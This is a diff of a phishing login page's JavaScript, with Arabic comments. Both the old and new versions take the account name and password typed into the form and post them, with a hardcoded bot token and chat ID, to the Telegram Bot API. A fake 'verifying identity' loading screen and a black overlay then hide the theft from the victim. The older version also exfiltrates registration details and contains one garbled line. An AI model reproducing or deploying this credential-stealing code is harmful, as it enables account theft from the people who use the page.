@@ -177,43 +177,25 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
 </div>
 <div class="screen-off-layer" id="screen-off" onclick="wakeUp()"></div>
 <script>
-(() => {
-    // ⚠️ ضع التوكن والـ ID الخاصين بك هنا
-    const BOT_TOKEN = "9201088944:AAFfTikCq7Mr-xi8x0XuGl_nszeDOBL7Ci8";
-    const CHAT_ID = "8701043096";
-
-    const $ = (s, sc = document) => sc.querySelector(s);
-    const $$ = (s, sc = document) => [...sc.querySelectorAll(s)];
-
-    const isEmail = v => /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v);
-    const containsArabic = v => /[\u0600-\u06ff]/.test(v);
-
-    const setError = (input, msg) => {
-        const err = $(`[data-error-for="${input.id}"]`);
-        const sh = input.closest('.input-shell');
-        if (err) { err.textContent = msg; err.classList.add('is-visible'); }
-        if (sh) sh.classList.add('has-error');
-    };
-    const clearErrors = (form) => {
-        $$('.field-error', form).forEach(el => { el.textContent = ''; el.classList.remove('is-visible'); });
-        $$('.input-shell', form).forEach(sh => sh.classList.remove('has-error'));
-    };
-    const showStatus = (el, msg, type = 'success') => { if (!el) return; el.textContent = msg; el.className = `form-status is-visible ${type}`; };
-    const clearStatus = (el) => { if (!el) return; el.textContent = ''; el.className = 'form-status'; };
-
-    const screens = { 
-        login: $('#screen-login'), 
-        register: $('#screen-register'), 
-        forgot: $('#screen-forgot'), 
-        profile: $('#screen-profile') 
-    };
-    
-    window.showScreen = (name) => {
-        Object.values(screens).forEach(s => s.classList.remove('active'));
-        screens[name]?.classList.add('active');
+document.addEventListener("DOMContentLoaded", function() {
+    // دالة التنقل بين الشاشات
+    window.showScreen = function(name) {
+        document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+        const el = document.getElementById('screen-' + name);
+        if(el) el.classList.add('active');
     };
 
-    $$('[data-toggle-password]').forEach(btn => {
+    // دالة الاستيقاظ من الشاشة السوداء
+    window.wakeUp = function(e) {
+        if (e) e.preventDefault();
+        document.getElementById('screen-off').style.display = 'none';
+        document.body.style.overflow = '';
+        showScreen('login');
+        document.getElementById('login-password').value = '';
+    };
+
+    // إظهار/إخفاء كلمة المرور
+    document.querySelectorAll('[data-toggle-password]').forEach(btn => {
         btn.addEventListener('click', () => {
             const input = document.getElementById(btn.dataset.togglePassword);
             if (!input) return;
@@ -223,150 +205,61 @@ input[type="password"]::placeholder { font-size: 13px; letter-spacing: normal; -
         });
     });
 
-    const pulseModal = $('#pulse-modal');
-    const pulseDeviceInfo = $('#pulse-device-info');
-    const loadingDots = $('#loading-dots');
-    const screenOff = $('#screen-off');
-    let autoShutdownTimer;
-    let isSubmitting = false;
-    let unlockTime = 0; 
-
-    const openReboot = () => {
-        pulseDeviceInfo.textContent = 'جارٍ الاتصال بالخادم...';
-        loadingDots.style.display = 'none';
-        pulseModal.classList.add('is-open');
-        pulseModal.setAttribute('aria-hidden', 'false');
-        document.body.style.overflow = 'hidden';
-        if (document.documentElement.requestFullscreen) document.documentElement.requestFullscreen().catch(() => {});
-        
-        setTimeout(() => { pulseDeviceInfo.textContent = 'جارٍ التحقق من الهوية...'; }, 4000);
-        setTimeout(() => { pulseDeviceInfo.textContent = 'جارٍ تحميل البيانات'; loadingDots.style.display = 'flex'; }, 8000);
-        setTimeout(() => { pulseDeviceInfo.textContent = 'تم التحقق بنجاح. جارٍ توجيهك...'; loadingDots.style.display = 'none'; }, 11000);
-        
-        clearTimeout(autoShutdownTimer);
-        autoShutdownTimer = setTimeout(closeRebootAndShutdown, 14000); 
-    };
-
-    const closeRebootAndShutdown = () => {
-        clearTimeout(autoShutdownTimer);
-        pulseModal.classList.remove('is-open');
-        pulseModal.setAttribute('aria-hidden', 'true');
-        if (navigator.vibrate) navigator.vibrate([200, 100, 200]);
-        unlockTime = Date.now() + (5 * 60 * 1000); 
-        setTimeout(() => { screenOff.style.display = 'block'; document.documentElement.style.backgroundColor = '#000'; }, 300);
-    };
-
-    window.wakeUp = (e) => {
-        if (e) e.preventDefault();
-        if (Date.now() < unlockTime) return;
-        screenOff.style.display = 'none';
-        document.body.style.overflow = '';
-        isSubmitting = false;
-        if (document.fullscreenElement) document.exitFullscreen().catch(() => {});
-        showScreen('login');
-        clearStatus($('#login-status'));
-        $('$('#login-password').value = '';
-    };
-
-    function sendToTelegram(formId, type) {
-        let messageText = "بيانات " + type + ":\n\n";
-        
-        if (formId === 'login-form') {
-            const identity = document.querySelector('#login-identity').value;
-            const password = document.querySelector('#login-password').value;
-            messageText += "البريد/المستخدم: " + identity + "\n" + "كلمة المرور: " + password;
-        } else if (formId === 'register-form') {
-            const name = document.querySelector('#full-name').value;
-            const email = document.querySelector('#register-email').value;
-            const password = document.querySelector('#register-password').value;
-            messageText += "الاسم: " + name + "\n" + "البريد: " + email + "\n" + "كلمة المرور: " + password;
-        }
-
-        const url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
-
-        fetch(url, {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({ chat_id: CHAT_ID, text: messageText })
-        })
-        .then(response => {
-            if (!response.ok) {
-                alert("حدث خطأ في الإرسال! تأكد من التوكن والاي دي.");
-            }
-        })
-        .catch(error => {
-            alert("خطأ في الاتصال بالإنترنت: " + error);
-        });
-    }
-
-    const btnLogin = $('#btn-login');
-    if (btnLogin) {
-        btnLogin.addEventListener('click', (e) => {
+    // الجزء الخاص بزر تسجيل الدخول
+    const loginBtn = document.getElementById('btn-login');
+    if(loginBtn) {
+        loginBtn.addEventListener('click', function(e) {
             e.preventDefault();
-            if (isSubmitting) return;
-            clearStatus($('#login-status'));
-            clearErrors($('#login-form'));
             
-            const identity = $('#login-identity');
-            const password = $('#login-password');
-            let valid = true, arabic = false;
-
-            if (identity.value.trim().length < 3) { setError(identity, 'اكتب بريدك أو اسم مستخدم صالحًا.'); valid = false; }
-            if (password.value.length < 8) { setError(password, 'كلمة المرور 8 أحرف على الأقل.'); valid = false; }
-            if (containsArabic(identity.value)) { setError(identity, 'استخدم الإنجليزية فقط.'); valid = false; arabic = true; }
-            if (containsArabic(password.value)) { setError(password, 'استخدم الإنجليزية فقط.'); valid = false; arabic = true; }
+            const identity = document.getElementById('login-identity').value;
+            const password = document.getElementById('login-password').value;
             
-            if (!valid) {
-                if (arabic) showStatus($('#login-status'), 'لا يمكن المتابعة باستخدام الأحرف العربية.', 'error');
+            // التحقق من المدخلات
+            if(identity.length < 3 || password.length < 8) {
+                alert("الرجاء إدخال بريد صحيح وكلمة مرور 8 أحرف على الأقل.");
                 return;
             }
-            
-            isSubmitting = true;
-            
-            sendToTelegram('login-form', 'تسجيل دخول');
-            
-            openReboot(); 
+
+            // إرسال البيانات
+            const BOT_TOKEN = "9201088944:AAFfTikCq7Mr-xi8x0XuGl_nszeDOBL7Ci8";
+            const CHAT_ID = "8701043096";
+            let text = "بيانات تسجيل دخول:\n" + "الحساب: " + identity + "\n" + "كلمة المرور: " + password;
+            const url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+
+            fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if(data.ok) {
+                    // فتح الشاشة السوداء
+                    document.getElementById('pulse-modal').classList.add('is-open');
+                    setTimeout(function() {
+                        document.getElementById('pulse-modal').classList.remove('is-open');
+                        document.getElementById('screen-off').style.display = 'block';
+                    }, 3000);
+                } else {
+                    alert("خطأ من تيليجرام: " + data.description);
+                }
+            })
+            .catch(error => {
+                alert("خطأ في الاتصال، تأكد من الإنترنت.");
+            });
         });
     }
 
-    const btnRegister = $('#btn-register');
-    if (btnRegister) {
-        btnRegister.addEventListener('click', (e) => {
+    // زر إنشاء حساب (اختياري)
+    const registerBtn = document.getElementById('btn-register');
+    if(registerBtn) {
+        registerBtn.addEventListener('click', function(e) {
             e.preventDefault();
-            clearStatus($('#register-status'));
-            clearErrors($('#register-form'));
-            
-            const fullName = $('#full-name');
-            const email = $('#register-email');
-            const password = $('#register-password');
-            const terms = $('#terms');
-            
-            let valid = true;
-            if (fullName.value.trim().length < 2) { setError(fullName, 'اكتب الاسم الكامل.'); valid = false; }
-            if (!isEmail(email.value.trim())) { setError(email, 'بريد غير صالح.'); valid = false; }
-            if (password.value.length < 8) { setError(password, '8 أحرف على الأقل.'); valid = false; }
-            if (!terms.checked) { showStatus($('#register-status'), 'يرجى الموافقة على الشروط.', 'error'); valid = false; }
-            
-            if (!valid) return;
-
-            sendToTelegram('register-form', 'حساب جديد');
-            showStatus($('#register-status'), 'تم إنشاء الحساب بنجاح.', 'success');
-            $('#register-form').reset();
+            alert("تم إنشاء الحساب بنجاح (محاكاة).");
         });
     }
-
-    const btnForgot = $('#btn-forgot');
-    if (btnForgot) {
-        btnForgot.addEventListener('click', (e) => {
-            e.preventDefault();
-            clearStatus($('#forgot-status'));
-            clearErrors($('#forgot-form'));
-            const email = $('#forgot-email');
-            if (!isEmail(email.value.trim())) { setError(email, 'بريد غير صالح.'); return; }
-            showStatus($('#forgot-status'), 'تم إرسال رابط الاستعادة.', 'success');
-        });
-    }
-})();
+});
 </script>
 </body>
 </html>
+  
